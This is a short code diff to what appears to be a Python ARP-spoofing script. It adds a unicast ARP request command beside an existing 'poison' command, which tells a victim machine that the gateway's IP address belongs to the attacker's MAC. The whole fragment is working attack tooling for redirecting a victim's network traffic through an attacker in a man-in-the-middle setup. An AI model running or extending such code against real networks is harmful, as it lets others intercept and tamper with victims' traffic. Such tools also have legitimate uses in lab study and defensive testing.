@@ -95,6 +95,9 @@ def main():
     elif cmd == "broadcast-request":
         send_arp(BCAST_MAC, attacker_mac, 1, attacker_mac, attacker_ip, ZERO_MAC, VICTIM_IP)
         print("SENT broadcast ARP request for", VICTIM_IP)
+    elif cmd == "unicast-request":
+        send_arp(VICTIM_MAC, attacker_mac, 1, attacker_mac, attacker_ip, ZERO_MAC, VICTIM_IP)
+        print("SENT unicast ARP request to victim MAC:", VICTIM_MAC)
     elif cmd == "poison":
         # Target only the victim MAC; never broadcast the poisoned mapping.
         send_arp(VICTIM_MAC, attacker_mac, 1, attacker_mac, GATEWAY_IP, ZERO_MAC, VICTIM_IP)
